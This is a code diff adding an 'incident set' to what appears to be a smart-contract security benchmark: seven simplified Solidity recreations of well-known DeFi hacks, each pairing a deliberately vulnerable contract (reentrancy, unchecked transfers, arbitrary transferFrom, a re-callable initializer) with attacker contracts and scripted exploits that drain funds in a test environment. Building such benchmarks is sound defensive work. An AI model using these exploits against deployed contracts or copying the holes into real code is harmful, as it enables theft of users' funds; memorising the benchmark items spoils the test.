@@ -612,3 +612,395 @@ contract Interest {
     originalWorks: false,
   },
 ];
+
+// Incident set: simplified recreations of the weakness behind well-known public hacks. Written for this benchmark (not
+// the original code; names and amounts are made up). Written and scored before any rule was changed for them: the
+// first score is kept in docs/future/audit-as-a-service.md next to the later one.
+const ERC20_MIN = `interface IERC20 {
+    function balanceOf(address) external view returns (uint256);
+    function approve(address spender, uint256 amount) external returns (bool);
+    function transfer(address to, uint256 amount) external returns (bool);
+    function transferFrom(address from, address to, uint256 amount) external returns (bool);
+}
+contract Coin {
+    mapping(address => uint256) public balanceOf;
+    mapping(address => mapping(address => uint256)) public allowance;
+    function mint(address to, uint256 a) external { balanceOf[to] += a; }
+    function approve(address s, uint256 a) external returns (bool) { allowance[msg.sender][s] = a; return true; }
+    function transfer(address to, uint256 a) external returns (bool) {
+        require(balanceOf[msg.sender] >= a, "balance"); balanceOf[msg.sender] -= a; balanceOf[to] += a; return true;
+    }
+    function transferFrom(address f, address to, uint256 a) external returns (bool) {
+        require(balanceOf[f] >= a && allowance[f][msg.sender] >= a, "allowance");
+        allowance[f][msg.sender] -= a; balanceOf[f] -= a; balanceOf[to] += a; return true;
+    }
+}`;
+
+export const INCIDENTS = [
+  {
+    name: 'The DAO (2016) pattern: shares paid out in ETH before they are burned',
+    finding: { tool: 'slither', rule: 'reentrancy-eth', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+contract SplitFund {
+    mapping(address => uint256) public shares;
+    uint256 public totalShares;
+    modifier onlyHolders() { require(shares[msg.sender] > 0, "not a holder"); _; }
+    function join() external payable { shares[msg.sender] += msg.value; totalShares += msg.value; }
+    function split() external onlyHolders returns (bool) {
+        uint256 payout = shares[msg.sender] * address(this).balance / totalShares;
+        (bool sent, ) = payable(msg.sender).call{value: payout}(""); // @bench-finding
+        require(sent, "payout failed");
+        totalShares -= shares[msg.sender];
+        shares[msg.sender] = 0;
+        return true;
+    }
+}
+contract Splitter {
+    SplitFund public fund;
+    uint256 public depth;
+    constructor(SplitFund f) { fund = f; }
+    function go() external payable { fund.join{value: msg.value}(); fund.split(); }
+    receive() external payable { if (depth < 6 && address(fund).balance > 0) { depth++; fund.split(); } }
+}
+contract Member {
+    SplitFund public fund;
+    constructor(SplitFund f) { fund = f; }
+    function enter() external payable { fund.join{value: msg.value}(); }
+    function leave() external { fund.split(); }
+    receive() external payable {}
+}`,
+    async exploit(env) {
+      const f = await env.deploy('SplitFund');
+      await f.send('alice', 'join', [], 10n * E);
+      const s = await env.deploy('Splitter', [f.address], 'mallory');
+      await env.ok(s.send('mallory', 'go', [], E));
+      return (await env.balance(s.address)) > E;
+    },
+    async works(env) {
+      const f = await env.deploy('SplitFund');
+      const m = await env.deploy('Member', [f.address]);
+      await f.send('alice', 'join', [], 3n * E);
+      if (!(await env.ok(m.send('alice', 'enter', [], E)))) return false;
+      if (!(await env.ok(m.send('alice', 'leave')))) return false;
+      return (await env.balance(m.address)) === E && (await f.call('totalShares')) === 3n * E;
+    },
+  },
+  {
+    name: 'Lendf.me / imBTC (2020) pattern: a token hook re-enters withdraw() during supply(), a stale balance is written back',
+    finding: { tool: 'slither', rule: 'reentrancy-no-eth', severity: 'medium' },
+    source: `pragma solidity ^0.8.20;
+interface ISenderHook { function tokensToSend(address from, address to, uint256 amount) external; }
+contract HookCoin {
+    mapping(address => uint256) public balanceOf;
+    mapping(address => mapping(address => uint256)) public allowance;
+    mapping(address => bool) public hooked;
+    function mint(address to, uint256 a) external { balanceOf[to] += a; }
+    function setHook(bool on) external { hooked[msg.sender] = on; }
+    function approve(address s, uint256 a) external returns (bool) { allowance[msg.sender][s] = a; return true; }
+    function transfer(address to, uint256 a) external returns (bool) { return _move(msg.sender, to, a); }
+    function transferFrom(address f, address to, uint256 a) external returns (bool) {
+        require(allowance[f][msg.sender] >= a, "allowance"); allowance[f][msg.sender] -= a; return _move(f, to, a);
+    }
+    function _move(address f, address to, uint256 a) internal returns (bool) {
+        if (hooked[f]) ISenderHook(f).tokensToSend(f, to, a); // like an ERC-777 sender hook
+        require(balanceOf[f] >= a, "balance"); balanceOf[f] -= a; balanceOf[to] += a; return true;
+    }
+}
+contract LendPool {
+    HookCoin public coin;
+    mapping(address => uint256) public supplied;
+    constructor(HookCoin c) { coin = c; }
+    function supply(uint256 amount) external {
+        uint256 before = supplied[msg.sender];
+        require(coin.transferFrom(msg.sender, address(this), amount), "transfer"); // @bench-finding
+        supplied[msg.sender] = before + amount;
+    }
+    function withdraw(uint256 amount) external {
+        require(supplied[msg.sender] >= amount, "supplied");
+        supplied[msg.sender] -= amount;
+        require(coin.transfer(msg.sender, amount), "transfer");
+    }
+}
+contract HookAttacker is ISenderHook {
+    HookCoin public coin; LendPool public pool; bool public armed;
+    constructor(HookCoin c, LendPool p) { coin = c; pool = p; }
+    function run() external {
+        coin.approve(address(pool), type(uint256).max);
+        pool.supply(10 ether);            // a first, honest deposit
+        coin.setHook(true); armed = true;
+        pool.supply(1);                   // the hook withdraws everything, then the stale balance is restored
+    }
+    function tokensToSend(address, address, uint256) external {
+        if (armed) { armed = false; pool.withdraw(pool.supplied(address(this))); }
+    }
+}`,
+    async exploit(env) {
+      const c = await env.deploy('HookCoin');
+      const p = await env.deploy('LendPool', [c.address]);
+      await c.send('alice', 'mint', [p.address, 100n * E]); // other users' funds already in the pool
+      const a = await env.deploy('HookAttacker', [c.address, p.address], 'mallory');
+      await c.send('mallory', 'mint', [a.address, 10n * E + 1n]);
+      await env.ok(a.send('mallory', 'run'));
+      return (await p.call('supplied', [a.address])) >= 10n * E && (await c.call('balanceOf', [a.address])) >= 10n * E;
+    },
+    async works(env) {
+      const c = await env.deploy('HookCoin');
+      const p = await env.deploy('LendPool', [c.address]);
+      await c.send('alice', 'mint', [env.addr('alice'), 5n * E]);
+      await c.send('alice', 'approve', [p.address, 5n * E]);
+      if (!(await env.ok(p.send('alice', 'supply', [5n * E])))) return false;
+      if (!(await env.ok(p.send('alice', 'withdraw', [2n * E])))) return false;
+      return (await p.call('supplied', [env.addr('alice')])) === 3n * E && (await c.call('balanceOf', [env.addr('alice')])) === 2n * E;
+    },
+  },
+  {
+    name: 'Force DAO (2021) pattern: staking mints shares when transferFrom returned false',
+    finding: { tool: 'slither', rule: 'unchecked-transfer', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+interface IERC20 {
+    function balanceOf(address) external view returns (uint256);
+    function transfer(address to, uint256 amount) external returns (bool);
+    function transferFrom(address from, address to, uint256 amount) external returns (bool);
+}
+contract SoftCoin {
+    mapping(address => uint256) public balanceOf;
+    mapping(address => mapping(address => uint256)) public allowance;
+    function mint(address to, uint256 a) external { balanceOf[to] += a; }
+    function approve(address s, uint256 a) external returns (bool) { allowance[msg.sender][s] = a; return true; }
+    function transfer(address to, uint256 a) external returns (bool) {
+        if (balanceOf[msg.sender] < a) return false; balanceOf[msg.sender] -= a; balanceOf[to] += a; return true;
+    }
+    function transferFrom(address f, address to, uint256 a) external returns (bool) {
+        if (balanceOf[f] < a || allowance[f][msg.sender] < a) return false;
+        allowance[f][msg.sender] -= a; balanceOf[f] -= a; balanceOf[to] += a; return true;
+    }
+}
+contract StakeShares {
+    IERC20 public immutable coin;
+    mapping(address => uint256) public shares;
+    uint256 public totalShares;
+    constructor(IERC20 c) { coin = c; }
+    function enter(uint256 amount) external {
+        uint256 pool = coin.balanceOf(address(this));
+        uint256 minted = totalShares == 0 || pool == 0 ? amount : amount * totalShares / pool;
+        coin.transferFrom(msg.sender, address(this), amount); // @bench-finding
+        shares[msg.sender] += minted;
+        totalShares += minted;
+    }
+    function leave(uint256 s) external {
+        uint256 amount = s * coin.balanceOf(address(this)) / totalShares;
+        shares[msg.sender] -= s;
+        totalShares -= s;
+        require(coin.transfer(msg.sender, amount), "transfer");
+    }
+}`,
+    async exploit(env) {
+      const c = await env.deploy('SoftCoin');
+      const s = await env.deploy('StakeShares', [c.address]);
+      await c.send('alice', 'mint', [env.addr('alice'), 10n * E]);
+      await c.send('alice', 'approve', [s.address, 10n * E]);
+      await s.send('alice', 'enter', [10n * E]);
+      await env.ok(s.send('mallory', 'enter', [1000n * E])); // mallory has no coins
+      const sh = await s.call('shares', [env.addr('mallory')]);
+      if (sh === 0n) return false;
+      await env.ok(s.send('mallory', 'leave', [sh]));
+      return (await c.call('balanceOf', [env.addr('mallory')])) > 0n;
+    },
+    async works(env) {
+      const c = await env.deploy('SoftCoin');
+      const s = await env.deploy('StakeShares', [c.address]);
+      await c.send('alice', 'mint', [env.addr('alice'), 10n * E]);
+      await c.send('alice', 'approve', [s.address, 10n * E]);
+      if (!(await env.ok(s.send('alice', 'enter', [10n * E])))) return false;
+      if (!(await env.ok(s.send('alice', 'leave', [10n * E])))) return false;
+      return (await c.call('balanceOf', [env.addr('alice')])) === 10n * E;
+    },
+  },
+  {
+    name: 'Multichain / AnySwap (2022) pattern: a "with permit" function pulls from a caller-chosen address; a token without permit lets it through',
+    finding: { tool: 'slither', rule: 'arbitrary-send-erc20-permit', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+${ERC20_MIN}
+interface IPermit { function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external; }
+contract PlainCoin is Coin {
+    fallback() external {} // no permit(): the call "succeeds" and does nothing, like WETH
+}
+contract BridgeRouter {
+    mapping(address => uint256) public outbound;
+    function swapOutWithPermit(address from, address token, uint256 amount, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external {
+        IPermit(token).permit(from, address(this), amount, deadline, v, r, s);
+        IERC20(token).transferFrom(from, address(this), amount); // @bench-finding
+        outbound[msg.sender] += amount;
+    }
+}`,
+    async exploit(env) {
+      const c = await env.deploy('PlainCoin');
+      const r = await env.deploy('BridgeRouter');
+      await c.send('alice', 'mint', [env.addr('alice'), 50n * E]);
+      await c.send('alice', 'approve', [r.address, 2n ** 255n]); // an old unlimited approval
+      const z = '0x' + '00'.repeat(32);
+      await env.ok(r.send('mallory', 'swapOutWithPermit', [env.addr('alice'), c.address, 50n * E, 0n, 0, z, z]));
+      return (await r.call('outbound', [env.addr('mallory')])) > 0n;
+    },
+    async works(env) {
+      const c = await env.deploy('PlainCoin');
+      const r = await env.deploy('BridgeRouter');
+      await c.send('alice', 'mint', [env.addr('alice'), 5n * E]);
+      await c.send('alice', 'approve', [r.address, 5n * E]);
+      const z = '0x' + '00'.repeat(32);
+      if (!(await env.ok(r.send('alice', 'swapOutWithPermit', [env.addr('alice'), c.address, 5n * E, 0n, 0, z, z])))) return false;
+      return (await r.call('outbound', [env.addr('alice')])) === 5n * E;
+    },
+  },
+  {
+    name: 'Parity multisig (2017) pattern: the init function can be called again after deployment',
+    finding: { tool: 'aderyn', rule: 'unprotected-initializer', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+contract SharedWallet {
+    address public owner;
+    uint256 public dailyLimit;
+    constructor(address o) { initWallet(o, 1 ether); }
+    function initWallet(address o, uint256 limit) public { // @bench-finding
+        owner = o;
+        dailyLimit = limit;
+    }
+    receive() external payable {}
+    function execute(address payable to, uint256 amount) external {
+        require(msg.sender == owner, "not the owner");
+        to.transfer(amount);
+    }
+}`,
+    async exploit(env) {
+      const w = await env.deploy('SharedWallet', [env.addr('alice')], 'alice');
+      await w.sendValue('alice', 5n * E);
+      await env.ok(w.send('mallory', 'initWallet', [env.addr('mallory'), 100n * E]));
+      const before = await env.balance('mallory');
+      await env.ok(w.send('mallory', 'execute', [env.addr('mallory'), 5n * E]));
+      return (await env.balance('mallory')) > before;
+    },
+    async works(env) {
+      const w = await env.deploy('SharedWallet', [env.addr('alice')], 'alice');
+      await w.sendValue('alice', 5n * E);
+      const to = '0x000000000000000000000000000000000000bEEF';
+      if (!(await env.ok(w.send('alice', 'execute', [to, E])))) return false;
+      return (await env.balance(to)) === E && (await w.call('owner')).toLowerCase() === env.addr('alice').toLowerCase();
+    },
+  },
+  {
+    name: 'Fei / Rari Fuse (2022) pattern: borrow() sends ETH before recording the debt; exitMarket() is entered meanwhile',
+    finding: { tool: 'slither', rule: 'reentrancy-eth', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+contract EthMarket {
+    mapping(address => uint256) public collateral;
+    mapping(address => uint256) public debt;
+    receive() external payable {}
+    function addCollateral() external payable { collateral[msg.sender] += msg.value; }
+    function borrow(uint256 amount) external {
+        require(debt[msg.sender] + amount <= collateral[msg.sender] / 2, "undercollateralized");
+        (bool ok, ) = msg.sender.call{value: amount}(""); // @bench-finding
+        require(ok, "send failed");
+        debt[msg.sender] += amount;
+    }
+    function repay() external payable { debt[msg.sender] -= msg.value; }
+    function exitMarket() external {
+        require(debt[msg.sender] == 0, "repay first");
+        uint256 c = collateral[msg.sender];
+        collateral[msg.sender] = 0;
+        payable(msg.sender).transfer(c);
+    }
+}
+contract Borrower {
+    EthMarket public m; bool public inBorrow;
+    constructor(EthMarket x) { m = x; }
+    function attack() external payable {
+        m.addCollateral{value: msg.value}();
+        inBorrow = true; m.borrow(msg.value / 2); inBorrow = false;
+    }
+    receive() external payable { if (inBorrow) { inBorrow = false; m.exitMarket(); } }
+}
+contract HonestBorrower {
+    EthMarket public m;
+    constructor(EthMarket x) { m = x; }
+    function open() external payable { m.addCollateral{value: msg.value}(); m.borrow(msg.value / 2); }
+    function close() external { m.repay{value: m.debt(address(this))}(); m.exitMarket(); }
+    receive() external payable {}
+}`,
+    async exploit(env) {
+      const m = await env.deploy('EthMarket');
+      await m.sendValue('alice', 20n * E);
+      const b = await env.deploy('Borrower', [m.address], 'mallory');
+      await env.ok(b.send('mallory', 'attack', [], 2n * E));
+      return (await env.balance(b.address)) > 2n * E;
+    },
+    async works(env) {
+      const m = await env.deploy('EthMarket');
+      await m.sendValue('alice', 20n * E);
+      const h = await env.deploy('HonestBorrower', [m.address]);
+      if (!(await env.ok(h.send('alice', 'open', [], 2n * E)))) return false;
+      if ((await env.balance(h.address)) !== E) return false;
+      if (!(await env.ok(h.send('alice', 'close')))) return false;
+      return (await env.balance(h.address)) === 2n * E && (await m.call('debt', [h.address])) === 0n;
+    },
+  },
+  {
+    name: 'Grim Finance (2021) pattern: depositFor() takes any token; a fake token re-enters and the same deposit is counted twice',
+    finding: { tool: 'slither', rule: 'reentrancy-no-eth', severity: 'medium' },
+    source: `pragma solidity ^0.8.20;
+${ERC20_MIN}
+contract GrimVault {
+    IERC20 public immutable want;
+    mapping(address => uint256) public shares;
+    uint256 public totalShares;
+    constructor(IERC20 w) { want = w; }
+    function depositFor(address token, uint256 amount, address user) external {
+        uint256 before = want.balanceOf(address(this));
+        IERC20(token).transferFrom(msg.sender, address(this), amount); // @bench-finding
+        uint256 got = want.balanceOf(address(this)) - before;
+        shares[user] += got;
+        totalShares += got;
+    }
+    function withdrawAll() external {
+        uint256 s = shares[msg.sender];
+        uint256 amount = s * want.balanceOf(address(this)) / totalShares;
+        shares[msg.sender] = 0;
+        totalShares -= s;
+        require(want.transfer(msg.sender, amount), "transfer");
+    }
+}
+contract FakeToken {
+    GrimVault public v; IERC20 public want; uint256 public left;
+    constructor(GrimVault x, IERC20 w) { v = x; want = w; }
+    function start(uint256 rounds, uint256 amount) external {
+        want.approve(address(v), type(uint256).max);
+        left = rounds;
+        v.depositFor(address(this), amount, address(this));
+        v.withdrawAll();
+    }
+    function transferFrom(address, address, uint256 amount) external returns (bool) {
+        if (left > 0) { left--; v.depositFor(address(this), amount, address(this)); }
+        else v.depositFor(address(want), amount, address(this));
+        return true;
+    }
+}`,
+    async exploit(env) {
+      const c = await env.deploy('Coin');
+      const v = await env.deploy('GrimVault', [c.address]);
+      await c.send('alice', 'mint', [env.addr('alice'), 100n * E]);
+      await c.send('alice', 'approve', [v.address, 100n * E]);
+      await v.send('alice', 'depositFor', [c.address, 100n * E, env.addr('alice')]);
+      const f = await env.deploy('FakeToken', [v.address, c.address], 'mallory');
+      await c.send('mallory', 'mint', [f.address, 10n * E]);
+      await env.ok(f.send('mallory', 'start', [3n, 10n * E]));
+      return (await c.call('balanceOf', [f.address])) > 10n * E;
+    },
+    async works(env) {
+      const c = await env.deploy('Coin');
+      const v = await env.deploy('GrimVault', [c.address]);
+      await c.send('alice', 'mint', [env.addr('alice'), 10n * E]);
+      await c.send('alice', 'approve', [v.address, 10n * E]);
+      if (!(await env.ok(v.send('alice', 'depositFor', [c.address, 10n * E, env.addr('alice')])))) return false;
+      if (!(await env.ok(v.send('alice', 'withdrawAll')))) return false;
+      return (await c.call('balanceOf', [env.addr('alice')])) === 10n * E;
+    },
+  },
+];
